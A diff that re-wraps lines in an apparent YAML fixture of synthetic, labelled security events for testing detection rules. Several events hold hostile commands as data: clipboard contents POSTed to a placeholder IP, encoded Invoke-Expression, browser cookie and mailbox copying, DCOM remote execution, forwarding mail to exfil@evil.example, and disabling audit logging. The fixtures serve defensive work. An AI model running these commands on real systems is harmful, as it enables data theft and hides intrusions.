+    ScriptBlockText: $s=[System.Text.Encoding]::UTF8.GetString([Convert]::FromBase64String("aWV4"));
+      Invoke-Expression $s
     EventData:
-      ScriptBlockText: $s=[System.Text.Encoding]::UTF8.GetString([Convert]::FromBase64String("aWV4")); Invoke-Expression $s
+      ScriptBlockText: $s=[System.Text.Encoding]::UTF8.GetString([Convert]::FromBase64String("aWV4"));
+        Invoke-Expression $s
     Message: Sanitized synthetic Windows event for rule fixture.
   phase3.5840.negative:
     synthetic: true
@@ -5780,7 +5840,8 @@ events:
     Channel: Microsoft-Windows-PowerShell/Operational
     EventID: '4104'
     EventData:
-      ScriptBlockText: $s=[System.Text.Encoding]::UTF8.GetString([Convert]::FromBase64String("aWV4")); Invoke-Expression $s
+      ScriptBlockText: $s=[System.Text.Encoding]::UTF8.GetString([Convert]::FromBase64String("aWV4"));
+        Invoke-Expression $s
     Message: Sanitized synthetic Windows event for rule fixture.
   phase3.5843.negative:
     synthetic: true
@@ -5815,7 +5876,8 @@ events:
     EventID: '4688'
     EventData:
       Image: C:\Windows\System32\netsh.exe
-      CommandLine: netsh interface portproxy add v4tov4 listenport=8080 connectaddress=192.0.2.10 connectport=443
+      CommandLine: netsh interface portproxy add v4tov4 listenport=8080 connectaddress=192.0.2.10
+        connectport=443
     Message: Sanitized synthetic Windows event for rule fixture.
   phase3.5845.negative:
     synthetic: true
@@ -5868,7 +5930,8 @@ events:
     Channel: Microsoft-Windows-PowerShell/Operational
     EventID: '4104'
     EventData:
-      ScriptBlockText: $c=[Activator]::CreateInstance([Type]::GetTypeFromProgID("MMC20.Application","10.0.0.5")); $c.Document.ActiveView.ExecuteShellCommand("cmd",$null,"/c calc","7")
+      ScriptBlockText: $c=[Activator]::CreateInstance([Type]::GetTypeFromProgID("MMC20.Application","10.0.0.5"));
+        $c.Document.ActiveView.ExecuteShellCommand("cmd",$null,"/c calc","7")
     Message: Sanitized synthetic Windows event for rule fixture.
   phase3.5848.negative:
     synthetic: true
@@ -5919,7 +5982,8 @@ events:
     EventID: '4688'
     EventData:
       Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
-      CommandLine: powershell.exe -c Copy-Item "$env:LOCALAPPDATA\Google\Chrome\User Data\Default\History" C:\Users\Public\hist.db
+      CommandLine: powershell.exe -c Copy-Item "$env:LOCALAPPDATA\Google\Chrome\User
+        Data\Default\History" C:\Users\Public\hist.db
     Message: Sanitized synthetic Windows event for rule fixture.
   phase3.5851.negative:
     synthetic: true
@@ -5936,7 +6000,8 @@ events:
     Channel: Microsoft-Windows-PowerShell/Operational
     EventID: '4104'
     EventData:
-      ScriptBlockText: $clip = Get-Clipboard; Invoke-WebRequest -Uri https://198.51.100.24/c -Method POST -Body $clip
+      ScriptBlockText: $clip = Get-Clipboard; Invoke-WebRequest -Uri https://198.51.100.24/c
+        -Method POST -Body $clip
     Message: Sanitized synthetic Windows event for rule fixture.
   phase3.5852.negative:
     synthetic: true
@@ -5997,7 +6062,8 @@ events:
     EventID: '4688'
     EventData:
       Image: C:\Windows\System32\robocopy.exe
-      CommandLine: robocopy.exe C:\Users\alice\AppData\Local\Microsoft\Outlook C:\Users\Public\loot *.ost
+      CommandLine: robocopy.exe C:\Users\alice\AppData\Local\Microsoft\Outlook C:\Users\Public\loot
+        *.ost
     Message: Sanitized synthetic Windows event for rule fixture.
   phase3.5856.negative:
     synthetic: true
@@ -6013,7 +6079,8 @@ events:
     timestamp: 1800000000
     source: log
     source_type: suricata_alert
-    log: suricata eve alert="ET MALWARE CobaltStrike Beacon" uri="/jquery-3.3.1.min.js" dst_ip=198.51.100.24
+    log: suricata eve alert="ET MALWARE CobaltStrike Beacon" uri="/jquery-3.3.1.min.js"
+      dst_ip=198.51.100.24
   phase3.5857.negative:
     synthetic: true
     timestamp: 1800000000
@@ -6037,7 +6104,8 @@ events:
     timestamp: 1800000000
     source: log
     source_type: zeek
-    log: zeek ssl validation_status="self signed certificate" subject="CN=Major Cobalt Strike" dst_ip=203.0.113.45
+    log: zeek ssl validation_status="self signed certificate" subject="CN=Major Cobalt
+      Strike" dst_ip=203.0.113.45
   phase3.5859.negative:
     synthetic: true
     timestamp: 1800000000
@@ -6121,7 +6189,8 @@ events:
     timestamp: 1800000000
     source: log
     source_type: suricata_alert
-    log: suricata eve alert="ET POLICY Outbound SSH/SFTP Large Upload" orig_bytes=52428800 dst_ip=203.0.113.45
+    log: suricata eve alert="ET POLICY Outbound SSH/SFTP Large Upload" orig_bytes=52428800
+      dst_ip=203.0.113.45
   phase3.5866.negative:
     synthetic: true
     timestamp: 1800000000
@@ -6199,7 +6268,8 @@ events:
     EventID: '1'
     EventData:
       Image: C:\Windows\System32\cmd.exe
-      CommandLine: cmd.exe /c copy "%LOCALAPPDATA%\Google\Chrome\User Data\Default\Network\Cookies" C:\Temp\c.db
+      CommandLine: cmd.exe /c copy "%LOCALAPPDATA%\Google\Chrome\User Data\Default\Network\Cookies"
+        C:\Temp\c.db
     Message: Sanitized synthetic Windows event for rule fixture.
   phase3.5871.negative:
     synthetic: true
@@ -6208,7 +6278,8 @@ events:
     EventID: '1'
     EventData:
       Image: C:\Program Files\Google\Chrome\Application\chrome.exe
-      CommandLine: '"C:\Program Files\Google\Chrome\Application\chrome.exe" --profile-directory="Default" "C:\Users\alice\AppData\Local\Google\Chrome\User Data\Default\Network\Cookies"'
+      CommandLine: '"C:\Program Files\Google\Chrome\Application\chrome.exe" --profile-directory="Default"
+        "C:\Users\alice\AppData\Local\Google\Chrome\User Data\Default\Network\Cookies"'
     Message: Sanitized synthetic Windows event for rule fixture.
   phase3.5872.positive:
     synthetic: true
@@ -6305,7 +6376,8 @@ events:
     timestamp: 1800000000
     source: log
     source_type: suricata_alert
-    log: suricata eve alert="ET EXPLOIT Possible ETERNALBLUE MS17-010 Echo Response" src_ip=198.51.100.24
+    log: suricata eve alert="ET EXPLOIT Possible ETERNALBLUE MS17-010 Echo Response"
+      src_ip=198.51.100.24
   phase3.5877.negative:
     synthetic: true
     timestamp: 1800000000
@@ -6528,7 +6600,8 @@ events:
     Channel: Microsoft-Windows-PowerShell/Operational
     EventID: '4104'
     EventData:
-      ScriptBlockText: $b=[Convert]::ToBase64String([IO.File]::ReadAllBytes("C:\Temp\p.bin")); Set-ItemProperty HKCU:\Software\App -Name Data -Value $b
+      ScriptBlockText: $b=[Convert]::ToBase64String([IO.File]::ReadAllBytes("C:\Temp\p.bin"));
+        Set-ItemProperty HKCU:\Software\App -Name Data -Value $b
     Message: Sanitized synthetic Windows event for rule fixture.
   phase3.5890.negative:
     synthetic: true
@@ -6562,7 +6635,8 @@ events:
     Channel: Microsoft-Windows-PowerShell/Operational
     EventID: '4104'
     EventData:
-      ScriptBlockText: Get-ChildItem C:\Users -Recurse -Include *.docx,*.xlsx | Compress-Archive -DestinationPath C:\Temp\docs.zip
+      ScriptBlockText: Get-ChildItem C:\Users -Recurse -Include *.docx,*.xlsx | Compress-Archive
+        -DestinationPath C:\Temp\docs.zip
     Message: Sanitized synthetic Windows event for rule fixture.
   phase3.5892.negative:
     synthetic: true
@@ -6616,7 +6690,8 @@ events:
     EventData:
       Image: C:\Windows\System32\rundll32.exe
       ImageLoaded: C:\Users\Public\tampered.dll
-    Message: 'Image loaded: C:\Users\Public\tampered.dll Signed: false SignatureStatus: Invalid'
+    Message: 'Image loaded: C:\Users\Public\tampered.dll Signed: false SignatureStatus:
+      Invalid'
   phase3.5895.negative:
     synthetic: true
     timestamp: 1800000000
@@ -6625,7 +6700,8 @@ events:
     EventData:
       Image: C:\Windows\System32\notepad.exe
       ImageLoaded: C:\Windows\System32\kernel32.dll
-    Message: 'Image loaded: C:\Windows\System32\kernel32.dll Signed: true SignatureStatus: Valid'
+    Message: 'Image loaded: C:\Windows\System32\kernel32.dll Signed: true SignatureStatus:
+      Valid'
   phase3.5896.positive:
     synthetic: true
     timestamp: 1800000000
@@ -6640,7 +6716,8 @@ events:
     Channel: Microsoft-Windows-PowerShell/Operational
     EventID: '4104'
     EventData:
-      ScriptBlockText: Get-Process | Sort-Object CPU -Descending | Select-Object -First 5
+      ScriptBlockText: Get-Process | Sort-Object CPU -Descending | Select-Object -First
+        5
     Message: Sanitized synthetic Windows event for rule fixture.
   phase3.5897.positive:
     synthetic: true
@@ -6649,7 +6726,8 @@ events:
     EventID: '1'
     EventData:
       Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
-      CommandLine: powershell.exe -c "(Get-WmiObject Win32_ComputerSystem).Manufacturer -match \"VMware|VirtualBox\""
+      CommandLine: powershell.exe -c "(Get-WmiObject Win32_ComputerSystem).Manufacturer
+        -match \"VMware|VirtualBox\""
     Message: Sanitized synthetic Windows event for rule fixture.
   phase3.5897.negative:
     synthetic: true
@@ -6703,7 +6781,8 @@ events:
     EventID: '1'
     EventData:
       Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
-      CommandLine: powershell.exe -c "Get-WinSystemLocale | Select-Object -ExpandProperty Name"
+      CommandLine: powershell.exe -c "Get-WinSystemLocale | Select-Object -ExpandProperty
+        Name"
     Message: Sanitized synthetic Windows event for rule fixture.
   phase3.5900.negative:
     synthetic: true
@@ -6737,19 +6816,22 @@ events:
     timestamp: 1800000000
     source: log
     source_type: m365_audit
-    log: m365 workload=Exchange operation=New-InboxRule user=alice@contoso.com src_ip=198.51.100.24 raw={"Parameters":[{"Name":"ForwardTo","Value":"exfil@evil.example"},{"Name":"DeleteMessage","Value":"True"}]}
+    log: m365 workload=Exchange operation=New-InboxRule user=alice@contoso.com src_ip=198.51.100.24
+      raw={"Parameters":[{"Name":"ForwardTo","Value":"exfil@evil.example"},{"Name":"DeleteMessage","Value":"True"}]}
   phase3.5902.negative:
     synthetic: true
     timestamp: 1800000000
     source: log
     source_type: m365_audit
-    log: m365 workload=Exchange operation=New-InboxRule user=alice@contoso.com src_ip=10.0.0.5 raw={"Parameters":[{"Name":"MoveToFolder","Value":"Receipts"}]}
+    log: m365 workload=Exchange operation=New-InboxRule user=alice@contoso.com src_ip=10.0.0.5
+      raw={"Parameters":[{"Name":"MoveToFolder","Value":"Receipts"}]}
   phase3.5903.positive:
     synthetic: true
     timestamp: 1800000000
     source: log
     source_type: m365_audit
-    log: m365 workload=Exchange operation=MailItemsAccessed user=alice@contoso.com src_ip=198.51.100.24 raw={"MailAccessType":"Bind","ClientInfoString":"Client=IMAP4"}
+    log: m365 workload=Exchange operation=MailItemsAccessed user=alice@contoso.com
+      src_ip=198.51.100.24 raw={"MailAccessType":"Bind","ClientInfoString":"Client=IMAP4"}
   phase3.5903.negative:
     synthetic: true
     timestamp: 1800000000
@@ -6761,7 +6843,8 @@ events:
     timestamp: 1800000000
     source: log
     source_type: m365_audit
-    log: m365 workload=SharePoint operation=FileSyncDownloadedFull user=alice@contoso.com src_ip=198.51.100.24 raw={"ObjectId":"https://contoso.sharepoint.com/sites/Finance/Q4.xlsx"}
+    log: m365 workload=SharePoint operation=FileSyncDownloadedFull user=alice@contoso.com
+      src_ip=198.51.100.24 raw={"ObjectId":"https://contoso.sharepoint.com/sites/Finance/Q4.xlsx"}
   phase3.5904.negative:
     synthetic: true
     timestamp: 1800000000
@@ -6773,7 +6856,8 @@ events:
     timestamp: 1800000000
     source: log
     source_type: m365_audit
-    log: m365 workload=Exchange operation=Add-MailboxPermission user=admin@contoso.com src_ip=198.51.100.24 raw={"AccessRights":"FullAccess","User":"attacker@contoso.com"}
+    log: m365 workload=Exchange operation=Add-MailboxPermission user=admin@contoso.com
+      src_ip=198.51.100.24 raw={"AccessRights":"FullAccess","User":"attacker@contoso.com"}
   phase3.5905.negative:
     synthetic: true
     timestamp: 1800000000
@@ -6785,37 +6869,43 @@ events:
     timestamp: 1800000000
     source: log
     source_type: m365_audit
-    log: m365 workload=AzureActiveDirectory operation="Add registered owner to device" user=alice@contoso.com src_ip=198.51.100.24
+    log: m365 workload=AzureActiveDirectory operation="Add registered owner to device"
+      user=alice@contoso.com src_ip=198.51.100.24
   phase3.5906.negative:
     synthetic: true
     timestamp: 1800000000
     source: log
     source_type: m365_audit
-    log: m365 workload=AzureActiveDirectory operation="UserLoggedIn" user=alice@contoso.com src_ip=10.0.0.5
+    log: m365 workload=AzureActiveDirectory operation="UserLoggedIn" user=alice@contoso.com
+      src_ip=10.0.0.5
   phase3.5907.positive:
     synthetic: true
     timestamp: 1800000000
     source: log
     source_type: m365_audit
-    log: m365 workload=Exchange operation=IntraOrgPhish user=alice@contoso.com src_ip=198.51.100.24 raw={"SendAs":"cfo@contoso.com"}
+    log: m365 workload=Exchange operation=IntraOrgPhish user=alice@contoso.com src_ip=198.51.100.24
+      raw={"SendAs":"cfo@contoso.com"}
   phase3.5907.negative:
     synthetic: true
     timestamp: 1800000000
     source: log
     source_type: m365_audit
-    log: m365 workload=Exchange operation=MailItemsAccessed user=alice@contoso.com src_ip=10.0.0.5
+    log: m365 workload=Exchange operation=MailItemsAccessed user=alice@contoso.com
+      src_ip=10.0.0.5
   phase3.5908.positive:
     synthetic: true
     timestamp: 1800000000
     source: log
     source_type: m365_audit
-    log: m365 workload=AzureActiveDirectory operation=Set-MsolDomainFederationSettings user=admin@contoso.com src_ip=198.51.100.24 raw={"ModifiedProperties":[{"Name":"SigningCertificate"}]}
+    log: m365 workload=AzureActiveDirectory operation=Set-MsolDomainFederationSettings
+      user=admin@contoso.com src_ip=198.51.100.24 raw={"ModifiedProperties":[{"Name":"SigningCertificate"}]}
   phase3.5908.negative:
     synthetic: true
     timestamp: 1800000000
     source: log
     source_type: m365_audit
-    log: m365 workload=AzureActiveDirectory operation=UpdateUser user=admin@contoso.com src_ip=10.0.0.5
+    log: m365 workload=AzureActiveDirectory operation=UpdateUser user=admin@contoso.com
+      src_ip=10.0.0.5
   phase3.5909.positive:
     synthetic: true
     timestamp: 1800000000
@@ -6845,7 +6935,8 @@ events:
     timestamp: 1800000000
     source: log
     source_type: suricata_alert
-    log: suricata eve alert="ET POLICY Outbound SMTP from Workstation" src_ip=172.16.20.3 dst_port=25
+    log: suricata eve alert="ET POLICY Outbound SMTP from Workstation" src_ip=172.16.20.3
+      dst_port=25
   phase3.5911.negative:
     synthetic: true
     timestamp: 1800000000
@@ -6857,7 +6948,8 @@ events:
     timestamp: 1800000000
     source: log
     source_type: suricata_alert
-    log: suricata eve alert="ET TROJAN ICMP Tunneling Large Payload" proto="ICMP" src_ip=172.16.20.3
+    log: suricata eve alert="ET TROJAN ICMP Tunneling Large Payload" proto="ICMP"
+      src_ip=172.16.20.3
   phase3.5912.negative:
     synthetic: true
     timestamp: 1800000000
@@ -6881,91 +6973,106 @@ events:
     timestamp: 1800000000
     source: log
     source_type: m365_audit
-    log: m365 workload=AzureActiveDirectory operation=SignIn user=alice@contoso.com error_code=500121 status="User declined the authentication"
+    log: m365 workload=AzureActiveDirectory operation=SignIn user=alice@contoso.com
+      error_code=500121 status="User declined the authentication"
   phase3.5914.negative:
     synthetic: true
     timestamp: 1800000000
     source: log
     source_type: m365_audit
-    log: m365 workload=AzureActiveDirectory operation=SignIn user=alice@contoso.com error_code=0 status="Success"
+    log: m365 workload=AzureActiveDirectory operation=SignIn user=alice@contoso.com
+      error_code=0 status="Success"
   phase3.5915.positive:
     synthetic: true
     timestamp: 1800000000
     source: log
     source_type: aws_cloudtrail
-    log: aws cloudtrail eventSource=cloudtrail.amazonaws.com eventName=StopLogging userIdentity=IAMUser user=dev01 src_ip=198.51.100.24
+    log: aws cloudtrail eventSource=cloudtrail.amazonaws.com eventName=StopLogging
+      userIdentity=IAMUser user=dev01 src_ip=198.51.100.24
   phase3.5915.negative:
     synthetic: true
     timestamp: 1800000000
     source: log
     source_type: aws_cloudtrail
-    log: aws cloudtrail eventSource=cloudtrail.amazonaws.com eventName=LookupEvents userIdentity=IAMUser user=soc01 src_ip=10.0.0.5
+    log: aws cloudtrail eventSource=cloudtrail.amazonaws.com eventName=LookupEvents
+      userIdentity=IAMUser user=soc01 src_ip=10.0.0.5
   phase3.5916.positive:
     synthetic: true
     timestamp: 1800000000
     source: log
     source_type: aws_cloudtrail
-    log: aws cloudtrail eventSource=s3.amazonaws.com eventName=DeleteBucketPublicAccessBlock userIdentity=IAMUser user=dev01 src_ip=198.51.100.24
+    log: aws cloudtrail eventSource=s3.amazonaws.com eventName=DeleteBucketPublicAccessBlock
+      userIdentity=IAMUser user=dev01 src_ip=198.51.100.24
   phase3.5916.negative:
     synthetic: true
     timestamp: 1800000000
     source: log
     source_type: aws_cloudtrail
-    log: aws cloudtrail eventSource=s3.amazonaws.com eventName=ListBuckets userIdentity=IAMUser user=dev01 src_ip=10.0.0.5
+    log: aws cloudtrail eventSource=s3.amazonaws.com eventName=ListBuckets userIdentity=IAMUser
+      user=dev01 src_ip=10.0.0.5
   phase3.5917.positive:
     synthetic: true
     timestamp: 1800000000
     source: log
     source_type: aws_cloudtrail
-    log: aws cloudtrail eventSource=signin.amazonaws.com eventName=ConsoleLogin userIdentity=Root user=root MFAUsed=No src_ip=198.51.100.24 raw={"responseElements":{"ConsoleLogin":"Success"}}
+    log: aws cloudtrail eventSource=signin.amazonaws.com eventName=ConsoleLogin userIdentity=Root
+      user=root MFAUsed=No src_ip=198.51.100.24 raw={"responseElements":{"ConsoleLogin":"Success"}}
   phase3.5917.negative:
     synthetic: true
     timestamp: 1800000000
     source: log
     source_type: aws_cloudtrail
-    log: aws cloudtrail eventSource=signin.amazonaws.com eventName=ConsoleLogin userIdentity=IAMUser user=alice MFAUsed=Yes src_ip=10.0.0.5 raw={"responseElements":{"ConsoleLogin":"Success"}}
+    log: aws cloudtrail eventSource=signin.amazonaws.com eventName=ConsoleLogin userIdentity=IAMUser
+      user=alice MFAUsed=Yes src_ip=10.0.0.5 raw={"responseElements":{"ConsoleLogin":"Success"}}
   phase3.5918.positive:
     synthetic: true
     timestamp: 1800000000
     source: log
     source_type: aws_cloudtrail
-    log: aws cloudtrail eventSource=ec2.amazonaws.com eventName=ModifySnapshotAttribute userIdentity=IAMUser user=dev01 src_ip=198.51.100.24 raw={"createVolumePermission":{"add":{"items":[{"userId":"999988887777"}]}}}
+    log: aws cloudtrail eventSource=ec2.amazonaws.com eventName=ModifySnapshotAttribute
+      userIdentity=IAMUser user=dev01 src_ip=198.51.100.24 raw={"createVolumePermission":{"add":{"items":[{"userId":"999988887777"}]}}}
   phase3.5918.negative:
     synthetic: true
     timestamp: 1800000000
     source: log
     source_type: aws_cloudtrail
-    log: aws cloudtrail eventSource=ec2.amazonaws.com eventName=DescribeSnapshots userIdentity=IAMUser user=dev01 src_ip=10.0.0.5
+    log: aws cloudtrail eventSource=ec2.amazonaws.com eventName=DescribeSnapshots
+      userIdentity=IAMUser user=dev01 src_ip=10.0.0.5
   phase3.5919.positive:
     synthetic: true
     timestamp: 1800000000
     source: log
     source_type: aws_cloudtrail
-    log: aws cloudtrail eventSource=ec2.amazonaws.com eventName=AuthorizeSecurityGroupIngress userIdentity=IAMUser user=dev01 src_ip=198.51.100.24 raw={"cidrIp":"0.0.0.0/0","fromPort":22}
+    log: aws cloudtrail eventSource=ec2.amazonaws.com eventName=AuthorizeSecurityGroupIngress
+      userIdentity=IAMUser user=dev01 src_ip=198.51.100.24 raw={"cidrIp":"0.0.0.0/0","fromPort":22}
   phase3.5919.negative:
     synthetic: true
     timestamp: 1800000000
     source: log
     source_type: aws_cloudtrail
-    log: aws cloudtrail eventSource=ec2.amazonaws.com eventName=AuthorizeSecurityGroupIngress userIdentity=IAMUser user=dev01 src_ip=10.0.0.5 raw={"cidrIp":"10.0.0.0/8","fromPort":443}
+    log: aws cloudtrail eventSource=ec2.amazonaws.com eventName=AuthorizeSecurityGroupIngress
+      userIdentity=IAMUser user=dev01 src_ip=10.0.0.5 raw={"cidrIp":"10.0.0.0/8","fromPort":443}
   phase3.5920.positive:
     synthetic: true
     timestamp: 1800000000
     source: log
     source_type: aws_cloudtrail
-    log: aws cloudtrail eventSource=secretsmanager.amazonaws.com eventName=GetSecretValue userIdentity=IAMUser user=dev01 src_ip=198.51.100.24 raw={"secretId":"prod/db/master"}
+    log: aws cloudtrail eventSource=secretsmanager.amazonaws.com eventName=GetSecretValue
+      userIdentity=IAMUser user=dev01 src_ip=198.51.100.24 raw={"secretId":"prod/db/master"}
   phase3.5920.negative:
     synthetic: true
     timestamp: 1800000000
     source: log
     source_type: aws_cloudtrail
-    log: aws cloudtrail eventSource=secretsmanager.amazonaws.com eventName=GetSecretValue userIdentity=AssumedRole user=eks-app-role src_ip=10.0.0.5
+    log: aws cloudtrail eventSource=secretsmanager.amazonaws.com eventName=GetSecretValue
+      userIdentity=AssumedRole user=eks-app-role src_ip=10.0.0.5
   phase3.5921.positive:
     synthetic: true
     timestamp: 1800000000
     source: log
     source_type: zeek
-    log: zeek http host="169.254.169.254" uri="/latest/meta-data/iam/security-credentials/" method="GET"
+    log: zeek http host="169.254.169.254" uri="/latest/meta-data/iam/security-credentials/"
+      method="GET"
   phase3.5921.negative:
     synthetic: true
     timestamp: 1800000000
@@ -6977,7 +7084,8 @@ events:
     timestamp: 1800000000
     source: log
     source_type: yara
-    log: yara_match rule=CyberCore_Binary_Padding_Overlay target_file=C:\Temp\padded.exe sha256=deadbeef
+    log: yara_match rule=CyberCore_Binary_Padding_Overlay target_file=C:\Temp\padded.exe
+      sha256=deadbeef
   phase3.5922.negative:
     synthetic: true
     timestamp: 1800000000
@@ -6989,7 +7097,8 @@ events:
     timestamp: 1800000000
     source: log
     source_type: yara
-    log: yara_match rule=CyberCore_Software_Packing_UPX_MPRESS target_file=C:\Users\Public\upx.exe sha256=deadbeef
+    log: yara_match rule=CyberCore_Software_Packing_UPX_MPRESS target_file=C:\Users\Public\upx.exe
+      sha256=deadbeef
   phase3.5923.negative:
     synthetic: true
     timestamp: 1800000000
@@ -7001,7 +7110,8 @@ events:
     timestamp: 1800000000
     source: log
     source_type: yara
-    log: yara_match rule=CyberCore_Steganography_Appended_PE_In_Image target_file=C:\Temp\logo.png sha256=deadbeef
+    log: yara_match rule=CyberCore_Steganography_Appended_PE_In_Image target_file=C:\Temp\logo.png
+      sha256=deadbeef
   phase3.5924.negative:
     synthetic: true
     timestamp: 1800000000
@@ -7013,7 +7123,8 @@ events:
     timestamp: 1800000000
     source: log
     source_type: yara
-    log: yara_match rule=CyberCore_Stripped_Or_Reflective_PE target_file=C:\Temp\refl.dll sha256=deadbeef
+    log: yara_match rule=CyberCore_Stripped_Or_Reflective_PE target_file=C:\Temp\refl.dll
+      sha256=deadbeef
   phase3.5925.negative:
     synthetic: true
     timestamp: 1800000000
@@ -7025,7 +7136,8 @@ events:
     timestamp: 1800000000
     source: log
     source_type: yara
-    log: yara_match rule=CyberCore_Embedded_Base64_PE_In_File target_file=C:\Users\Public\dropper.svg sha256=deadbeef
+    log: yara_match rule=CyberCore_Embedded_Base64_PE_In_File target_file=C:\Users\Public\dropper.svg
+      sha256=deadbeef
   phase3.5926.negative:
     synthetic: true
     timestamp: 1800000000
@@ -7048,7 +7160,8 @@ events:
     EventID: '13'
     EventData:
       Image: C:\Windows\System32\svchost.exe
-      TargetObject: HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\CapabilityAccessManager\ConsentStore\microphone\NonPackaged\C:#Program Files#Google#Chrome#Application#chrome.exe\LastUsedTimeStart
+      TargetObject: HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\CapabilityAccessManager\ConsentStore\microphone\NonPackaged\C:#Program
+        Files#Google#Chrome#Application#chrome.exe\LastUsedTimeStart
     Message: Sanitized synthetic Windows event for rule fixture.
   phase3.5928.positive:
     synthetic: true
@@ -7092,7 +7205,8 @@ events:
     source: log
     platform: windows
     channel: windows-silketw
-    log: silketw provider=Microsoft-Windows-Threat-Intelligence api=NtAllocateVirtualMemory target=lsass.exe src_proc=C:\Temp\loader.exe
+    log: silketw provider=Microsoft-Windows-Threat-Intelligence api=NtAllocateVirtualMemory
+      target=lsass.exe src_proc=C:\Temp\loader.exe
   phase3.5930.negative:
     synthetic: true
     timestamp: 1800000000
@@ -7134,28 +7248,32 @@ events:
     source: log
     platform: linux
     channel: linux-auditd
-    log: 'type=ADD_USER msg=audit(1800000000.001:100): op=adding user acct="lab-user" res=success'
+    log: 'type=ADD_USER msg=audit(1800000000.001:100): op=adding user acct="lab-user"
+      res=success'
   phase3.6001.negative:
     synthetic: true
     timestamp: 1800000000
     source: log
     platform: linux
     channel: linux-auditd
-    log: 'type=USER_AUTH msg=audit(1800000000.001:100): op=PAM:authentication acct="lab-user" res=success'
+    log: 'type=USER_AUTH msg=audit(1800000000.001:100): op=PAM:authentication acct="lab-user"
+      res=success'
   phase3.6002.positive:
     synthetic: true
     timestamp: 1800000000
     source: log
     platform: linux
     channel: linux-auditd
-    log: 'type=USER_MGMT msg=audit(1800000000.001:100): op=adding user to group acct="lab-user" res=success'
+    log: 'type=USER_MGMT msg=audit(1800000000.001:100): op=adding user to group acct="lab-user"
+      res=success'
   phase3.6002.negative:
     synthetic: true
     timestamp: 1800000000
     source: log
     platform: linux
     channel: linux-auditd
-    log: 'type=USER_AUTH msg=audit(1800000000.001:100): op=PAM:authentication acct="lab-user" res=success'
+    log: 'type=USER_AUTH msg=audit(1800000000.001:100): op=PAM:authentication acct="lab-user"
+      res=success'
   phase3.6003.positive:
     synthetic: true
     timestamp: 1800000000
@@ -7218,7 +7336,8 @@ events:
     source: log
     platform: linux
     channel: linux-auditd
-    log: 'type=EXECVE msg=audit(1800000000.001:4): argc=2 a0="/usr/bin/nmap" a1="-sV 192.0.2.10"'
+    log: 'type=EXECVE msg=audit(1800000000.001:4): argc=2 a0="/usr/bin/nmap" a1="-sV
+      192.0.2.10"'
   phase3.6007.negative:
     synthetic: true
     timestamp: 1800000000
@@ -7232,7 +7351,8 @@ events:
     source: log
     platform: linux
     channel: linux-auditd
-    log: 'type=EXECVE msg=audit(1800000000.001:5): argc=3 a0="systemctl" a1="enable" a2="lab.timer"'
+    log: 'type=EXECVE msg=audit(1800000000.001:5): argc=3 a0="systemctl" a1="enable"
+      a2="lab.timer"'
   phase3.6008.negative:
     synthetic: true
     timestamp: 1800000000
@@ -7260,21 +7380,24 @@ events:
     source: log
     platform: linux
     channel: linux-auditd
-    log: 'type=SYSCALL msg=audit(1800000000.001:7): arch=c000003e syscall=59 success=yes exe="/tmp/payload"'
+    log: 'type=SYSCALL msg=audit(1800000000.001:7): arch=c000003e syscall=59 success=yes
+      exe="/tmp/payload"'
   phase3.6010.negative:
     synthetic: true
     timestamp: 1800000000
     source: log
     platform: linux
     channel: linux-auditd
-    log: 'type=SYSCALL msg=audit(1800000000.001:7): arch=c000003e syscall=59 success=yes exe="/usr/bin/ls"'
+    log: 'type=SYSCALL msg=audit(1800000000.001:7): arch=c000003e syscall=59 success=yes
+      exe="/usr/bin/ls"'
   phase3.6011.positive:
     synthetic: true
     timestamp: 1800000000
     source: log
     platform: linux
     channel: linux-auditd
-    log: 'type=EXECVE msg=audit(1800000000.001:8): argc=3 a0="systemctl" a1="start" a2="lab-agent.service"'
+    log: 'type=EXECVE msg=audit(1800000000.001:8): argc=3 a0="systemctl" a1="start"
+      a2="lab-agent.service"'
   phase3.6011.negative:
     synthetic: true
     timestamp: 1800000000
@@ -7288,7 +7411,8 @@ events:
     source: log
     platform: linux
     channel: linux-auditd
-    log: 'type=EXECVE msg=audit(1800000000.001:9): argc=3 a0="systemctl" a1="stop" a2="auditd.service"'
+    log: 'type=EXECVE msg=audit(1800000000.001:9): argc=3 a0="systemctl" a1="stop"
+      a2="auditd.service"'
   phase3.6012.negative:
     synthetic: true
     timestamp: 1800000000
@@ -7316,7 +7440,8 @@ events:
     source: log
     platform: linux
     channel: linux-auditd
-    log: 'type=EXECVE msg=audit(1800000000.001:11): argc=3 a0="editor" a1="--write" a2="/home/lab/.config/autostart/agent.desktop"'
+    log: 'type=EXECVE msg=audit(1800000000.001:11): argc=3 a0="editor" a1="--write"
+      a2="/home/lab/.config/autostart/agent.desktop"'
   phase3.6014.negative:
     synthetic: true
     timestamp: 1800000000
@@ -7351,7 +7476,8 @@ events:
     source: log
     platform: linux
     channel: linux-auth
-    log: 'sshd[1234]: Failed password for invalid user lab-user from 192.0.2.10 port 22 ssh2'
+    log: 'sshd[1234]: Failed password for invalid user lab-user from 192.0.2.10 port
+      22 ssh2'
   phase3.6017.positive:
     synthetic: true
     timestamp: 1800000000
@@ -7372,14 +7498,16 @@ events:
     source: log
     platform: linux
     channel: linux-auditd
-    log: 'type=EXECVE msg=audit(1800000000.001:14): argc=3 a0="systemctl" a1="stop" a2="auditd.service"'
+    log: 'type=EXECVE msg=audit(1800000000.001:14): argc=3 a0="systemctl" a1="stop"
+      a2="auditd.service"'
   phase3.6018.negative:
     synthetic: true
     timestamp: 1800000000
     source: log
     platform: linux
     channel: linux-auditd
-    log: 'type=EXECVE msg=audit(1800000000.001:14): argc=3 a0="systemctl" a1="restart" a2="cron.service"'
+    log: 'type=EXECVE msg=audit(1800000000.001:14): argc=3 a0="systemctl" a1="restart"
+      a2="cron.service"'
   phase3.6019.positive:
     synthetic: true
     timestamp: 1800000000
@@ -7428,7 +7556,8 @@ events:
     source: log
     platform: linux
     channel: linux-auditd
-    log: 'type=EXECVE msg=audit(1800000000.001:18): argc=3 a0="journalctl" a1="--vacuum-time" a2="1s"'
+    log: 'type=EXECVE msg=audit(1800000000.001:18): argc=3 a0="journalctl" a1="--vacuum-time"
+      a2="1s"'
   phase3.6022.negative:
     synthetic: true
     timestamp: 1800000000
@@ -7450,100 +7579,497 @@ events:
     platform: linux
     channel: linux-auditd
     log: 'type=EXECVE msg=audit(1800000000.001:19): argc=2 a0="keepassxc-cli" a1="help"'
-  phase3.6050.positive:
